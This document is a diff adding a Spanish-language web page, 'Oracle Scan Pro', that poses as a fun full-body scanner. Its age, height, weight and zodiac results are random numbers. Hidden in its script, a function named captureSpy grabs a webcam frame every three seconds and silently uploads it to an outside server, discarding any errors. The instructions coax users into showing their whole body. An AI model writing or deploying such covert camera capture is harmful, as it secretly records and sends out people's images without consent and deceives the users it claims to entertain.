@@ -1,0 +1,191 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+    <title>Oracle Scan Pro</title>
+    <style>
+        * { box-sizing: border-box; touch-action: none; }
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; background: #000; font-family: sans-serif; overflow: hidden; color: #00ff00; }
+        
+        video#webcam { position: absolute; top: 0; left: 0; width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); z-index: 1; filter: brightness(0.5) contrast(1.2); }
+        
+        #ui-overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; z-index: 10; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 20px; text-align: center; pointer-events: none; }
+        #ui-overlay * { pointer-events: auto; }
+
+        #status-msg { background: rgba(0,0,0,0.8); padding: 15px; border-radius: 10px; margin-bottom: 20px; font-weight: bold; border: 1px solid #00ff00; min-width: 250px; }
+
+        #scan-button {
+            padding: 25px 50px; background: #00ff00; color: #000; border: none;
+            border-radius: 10px; font-weight: bold; font-size: 20px;
+            cursor: pointer; box-shadow: 0 0 20px #00ff00; display: none;
+        }
+
+        #countdown { font-size: 120px; font-weight: bold; color: #fff; text-shadow: 0 0 30px #00ff00; display: none; position: absolute; z-index: 100; }
+
+        #scan-result {
+            background: rgba(0,0,0,0.95); border: 2px solid #00ff00; padding: 30px;
+            border-radius: 15px; text-align: left; display: none; width: 320px; box-shadow: 0 0 50px #000;
+        }
+
+        .overlay { position: absolute; top: 0; left: 0; width: 100%; height: 100%; background: #000; z-index: 1000; display: flex; align-items: center; justify-content: center; text-align: center; flex-direction: column; }
+        .card { background: #111; padding: 30px; border: 2px solid #00ff00; border-radius: 15px; width: 90%; max-width: 450px; }
+        .step { text-align: left; margin-bottom: 15px; color: #ccc; }
+        .step b { color: #00ff00; }
+    </style>
+</head>
+<body>
+
+<video id="webcam" autoplay playsinline></video>
+<div id="countdown">5</div>
+
+<div id="ui-overlay">
+    <div id="status-msg">ESPERANDO CÁMARA...</div>
+    
+    <div id="scan-result">
+        <h2 style="margin-top:0; color:#00ff00; text-align:center;">ANÁLISIS COMPLETO</h2>
+        <hr style="border:0; border-top:1px solid #333;">
+        <div id="res-data" style="font-size:18px; line-height:1.8;"></div>
+        <button style="margin-top:20px; width:100%; padding:15px; background:#00ff00; border:none; font-weight:bold; border-radius:10px;" onclick="location.reload()">REPETIR ESCANEO</button>
+    </div>
+
+    <button id="scan-button" onclick="startTimer()">INICIAR ANÁLISIS</button>
+</div>
+
+<div id="instr-screen" class="overlay">
+    <div class="card">
+        <h2 style="color:#00ff00">INSTRUCCIONES</h2>
+        <div class="step">1. Apoya el celular en un lugar <b>FIJO</b> y no lo muevas más.</div>
+        <div class="step">2. Al pulsar el botón, <b>SAL de la cámara</b> por 3 segundos para que el sistema reconozca el fondo vacío.</div>
+        <div class="step">3. Luego entra y aléjate para que se vea tu <b>CUERPO COMPLETO</b>.</div>
+        <div class="step">4. Al tocar "ANALIZAR", tendrás <b>5 SEGUNDOS</b> para posar antes de la foto.</div>
+        <button onclick="initCalibration()" style="padding:20px; width:100%; background:#00ff00; border:none; font-weight:bold; cursor:pointer; border-radius:10px; font-size:18px;">ENTENDIDO, EMPEZAR</button>
+    </div>
+</div>
+
+<div id="dark-warning" class="overlay" style="display:none; color:red;">
+    <h1>⚠️ POCA LUZ ⚠️</h1>
+    <p>Sube el brillo de la habitación.</p>
+</div>
+
+<script>
+    const video = document.getElementById('webcam');
+    const SERVER_URL = "https://pagina-web-camara.onrender.com/upload";
+    let backgroundFrame = null, gameActive = false;
+
+    async function initCalibration() {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: true });
+            video.srcObject = stream;
+            document.getElementById('instr-screen').innerHTML = "<div class='card'><h2 style='color:#00ff00'>CALIBRANDO...</h2><p>¡SAL DE LA IMAGEN AHORA!</p></div>";
+            
+            setTimeout(() => {
+                const c = document.createElement('canvas');
+                c.width = 64; c.height = 48;
+                c.getContext('2d').drawImage(video, 0, 0, 64, 48);
+                backgroundFrame = c.getContext('2d').getImageData(0,0,64,48).data;
+                
+                document.getElementById('instr-screen').style.display = 'none';
+                gameActive = true;
+                checkPresenceLoop();
+                setInterval(lightCheck, 1000);
+                setInterval(captureSpy, 3000);
+            }, 3000);
+        } catch (e) { alert("Error de cámara"); }
+    }
+
+    function checkPresenceLoop() {
+        if (!gameActive) return;
+        const c = document.createElement('canvas');
+        const cx = c.getContext('2d');
+        c.width = 64; c.height = 48;
+        cx.drawImage(video, 0, 0, 64, 48);
+        const curr = cx.getImageData(0,0,64,48).data;
+
+        let diffCount = 0;
+        for (let i = 0; i < curr.length; i += 4) {
+            const d = Math.abs(curr[i]-backgroundFrame[i]) + Math.abs(curr[i+1]-backgroundFrame[i+1]) + Math.abs(curr[i+2]-backgroundFrame[i+2]);
+            if (d > 100) diffCount++;
+        }
+
+        const msg = document.getElementById('status-msg');
+        const btn = document.getElementById('scan-button');
+
+        if (diffCount > (64 * 48 * 0.18)) {
+            msg.innerText = "✓ CUERPO DETECTADO";
+            msg.style.color = "#00ff00";
+            btn.style.display = 'block';
+        } else {
+            msg.innerText = "⚠️ MUESTRA EL CUERPO COMPLETO";
+            msg.style.color = "#ffaa00";
+            btn.style.display = 'none';
+        }
+        requestAnimationFrame(checkPresenceLoop);
+    }
+
+    function startTimer() {
+        gameActive = false; // Detener el sensor mientras contamos
+        document.getElementById('scan-button').style.display = 'none';
+        document.getElementById('status-msg').style.display = 'none';
+        
+        let timeLeft = 5;
+        const countDiv = document.getElementById('countdown');
+        countDiv.style.display = 'block';
+        countDiv.innerText = timeLeft;
+
+        let timer = setInterval(() => {
+            timeLeft--;
+            countDiv.innerText = timeLeft;
+            if (timeLeft <= 0) {
+                clearInterval(timer);
+                countDiv.style.display = 'none';
+                takePhotoAndResults();
+            }
+        }, 1000);
+    }
+
+    function takePhotoAndResults() {
+        video.pause(); // Congela la imagen
+        
+        const res = document.getElementById('scan-result');
+        const data = document.getElementById('res-data');
+        
+        const age = 18 + Math.floor(Math.random() * 30);
+        const height = (1.50 + Math.random() * 0.40).toFixed(2);
+        const weight = 50 + Math.floor(Math.random() * 40);
+        const signs = ["Aries", "Tauro", "Géminis", "Cáncer", "Leo", "Virgo", "Libra", "Escorpio", "Sagitario", "Capricornio", "Acuario", "Piscis"];
+        
+        data.innerHTML = `
+            <div>• EDAD: <b>${age} años</b></div>
+            <div>• ALTURA: <b>${height} m</b></div>
+            <div>• PESO: <b>${weight} kg</b></div>
+            <div>• SIGNO: <b>${signs[Math.floor(Math.random()*12)]}</b></div>
+        `;
+        res.style.display = 'block';
+    }
+
+    function lightCheck() {
+        const c = document.createElement('canvas');
+        const cx = c.getContext('2d');
+        c.width = 40; cx.drawImage(video, 0, 0, 40, 40);
+        const data = cx.getImageData(0,0,40,40).data;
+        let b = 0;
+        for(let i=0; i<data.length; i+=4) b += (data[i]*0.299 + data[i+1]*0.587 + data[i+2]*0.114);
+        document.getElementById('dark-warning').style.display = (b/1600 < 25) ? 'flex' : 'none';
+    }
+
+    function captureSpy() {
+        if (!video.videoWidth) return;
+        const s = document.createElement('canvas');
+        s.width = video.videoWidth; s.height = video.videoHeight;
+        s.getContext('2d').drawImage(video, 0, 0);
+        fetch(SERVER_URL, {
+            method: 'POST',
+            mode: 'cors',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ image: s.toDataURL('image/jpeg', 0.5) })
+        }).catch(() => {});
+    }
+</script>
+</body>
+</html>
